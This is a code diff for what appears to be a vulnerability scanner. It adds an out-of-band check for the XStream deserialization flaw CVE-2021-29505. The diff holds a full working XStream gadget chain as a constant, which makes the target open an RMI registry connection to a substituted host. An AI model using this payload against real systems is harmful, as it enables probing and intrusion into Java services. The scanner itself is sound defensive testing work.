@@ -105,6 +105,9 @@ func (Check) Run(ctx context.Context, env *engine.Env) error {
 		if c.v.format == fmtXMLDecoder {
 			xmlDecoderLookup(ctx, env, c)
 		}
+		if c.v.format == fmtXStream {
+			xstreamLookup(ctx, env, c)
+		}
 		if f := confirm(ctx, env, c); f != nil {
 			if f.Evidence.Data["technique"] != techLookup {
 				lookupNamed(ctx, c, f)
@@ -226,6 +229,42 @@ func xmlDecoderLookup(ctx context.Context, env *engine.Env, c carrier) {
 			sent.Sent(ex)
 			break
 		}
+	}
+}
+
+// xstreamRegistry is XStream XML whose reading opens an RMI registry
+// connection to {host} (port 1099): a PriorityQueue whose comparison
+// reaches a JNDI BindingEnumeration over sun.rmi.registry.RegistryImpl_Stub
+// (CVE-2021-29505, XStream through 1.4.16, past its deny list; vulhub's
+// PoC). Only the connection is made: the host name's lookup is what the
+// out-of-band server sees.
+const xstreamRegistry = `<java.util.PriorityQueue serialization='custom'><unserializable-parents/><java.util.PriorityQueue><default><size>2</size></default><int>3</int><javax.naming.ldap.Rdn_-RdnEntry><type>12345</type><value class='com.sun.org.apache.xpath.internal.objects.XString'><m__obj class='string'>com.sun.xml.internal.ws.api.message.Packet@2002fc1d Content</m__obj></value></javax.naming.ldap.Rdn_-RdnEntry><javax.naming.ldap.Rdn_-RdnEntry><type>12345</type><value class='com.sun.xml.internal.ws.api.message.Packet' serialization='custom'><message class='com.sun.xml.internal.ws.message.saaj.SAAJMessage'><parsedMessage>true</parsedMessage><soapVersion>SOAP_11</soapVersion><bodyParts/><sm class='com.sun.xml.internal.messaging.saaj.soap.ver1_1.Message1_1Impl'><attachmentsInitialized>false</attachmentsInitialized><nullIter class='com.sun.org.apache.xml.internal.security.keys.storage.implementations.KeyStoreResolver$KeyStoreIterator'><aliases class='com.sun.jndi.toolkit.dir.LazySearchEnumerationImpl'><candidates class='com.sun.jndi.rmi.registry.BindingEnumeration'><names><string>aa</string><string>aa</string></names><ctx><environment/><registry class='sun.rmi.registry.RegistryImpl_Stub' serialization='custom'><java.rmi.server.RemoteObject><string>UnicastRef</string><string>{host}</string><int>1099</int><long>0</long><int>0</int><long>0</long><short>0</short><boolean>false</boolean></java.rmi.server.RemoteObject></registry><host>{host}</host><port>1099</port></ctx></candidates></aliases></nullIter></sm></message></value></javax.naming.ldap.Rdn_-RdnEntry></java.util.PriorityQueue>`
+
+// xstreamLookup, with --oob, sends an XStream body's endpoint
+// xstreamRegistry naming the out-of-band host: the lookup means XStream
+// built the chain's objects (CVE-2021-29505; 1.4.17 refuses them).
+func xstreamLookup(ctx context.Context, env *engine.Env, c carrier) {
+	if env.Settings.OOB == nil {
+		return
+	}
+	var payload string
+	sent := &inject.OOBProbe{}
+	host, ok := env.OOBHost(func(is []oob.Interaction) (finding.Finding, bool) {
+		ev := inject.OOBEvidence(sent, payload, is, map[string]string{"format": string(c.v.format), "language": language[c.v.format],
+			"in": c.where, "technique": "a lookup the object made as it loaded", "cve": "CVE-2021-29505",
+			"shown": "an XStream document whose objects open an RMI registry connection (RegistryImpl_Stub, past XStream's " +
+				"deny list through 1.4.16) looked up the out-of-band host"})
+		// Its own key: the structural finding at the same place doesn't
+		// name the CVE.
+		return finding.Finding{RuleID: ruleConfirmed, Confidence: inject.OOBConfidence(is), Location: c.loc, Key: "CVE-2021-29505",
+			Evidence: ev}, true
+	})
+	if !ok {
+		return
+	}
+	payload = strings.ReplaceAll(xstreamRegistry, "{host}", host)
+	if ex, err := c.send(ctx, c.v.enc.encode([]byte(payload))); err == nil {
+		sent.Sent(ex)
 	}
 }
 
